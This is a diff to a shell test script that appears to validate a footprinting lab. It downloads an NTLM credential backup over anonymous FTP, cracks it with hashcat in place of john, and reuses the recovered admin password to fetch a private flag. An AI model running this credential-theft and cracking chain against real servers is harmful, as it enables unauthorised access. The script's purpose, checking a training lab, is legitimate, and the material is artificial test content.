@@ -38,13 +38,13 @@ echo "PASS FTP: anonymous directory enumeration"
 curl --fail --silent --show-error --user 'anonymous:anonymous' "ftp://${HOST}/public/legacy-admin.ntlm" -o "$tmp/legacy-admin.ntlm"
 test -s "$tmp/legacy-admin.ntlm"
 echo "PASS FTP: anonymous credential backup download"
-john --format=NT --wordlist=/usr/local/share/footprinting-ftp-wordlist.txt "$tmp/legacy-admin.ntlm" >"$tmp/john.log" 2>&1 || true
-john_show="$(john --show --format=NT "$tmp/legacy-admin.ntlm" 2>&1 || true)"
-if ! grep -Fq 'password' <<<"$john_show"; then
-  printf 'John did not recover the expected NTLM password. John output:\\n%s\\n' "$(cat "$tmp/john.log")" "$john_show" >&2
+hashcat --version >/dev/null
+hashcat -m 1000 -a 0 "$tmp/legacy-admin.ntlm" /usr/local/share/footprinting-ftp-wordlist.txt --potfile-path "$tmp/hashcat.pot" --outfile "$tmp/hashcat-cracked.txt" --quiet >"$tmp/hashcat.log" 2>&1 || true
+if ! grep -Fq 'password' "$tmp/hashcat-cracked.txt" 2>/dev/null; then
+  printf 'Hashcat did not recover the expected NTLM password. Hashcat output:\\n%s\\n' "$(cat "$tmp/hashcat.log")" >&2
   exit 1
 fi
-echo "PASS FTP: NTLM hash identification and offline password recovery"
+echo "PASS FTP: NTLM mode 1000 offline password recovery"
 
 ftp_private_output="$(curl --fail --silent --show-error --user 'admin:password' "ftp://${HOST}/private/quarterly-archive.txt")"
 grep -Fq "$FTP_PRIVATE_FLAG" <<<"$ftp_private_output"
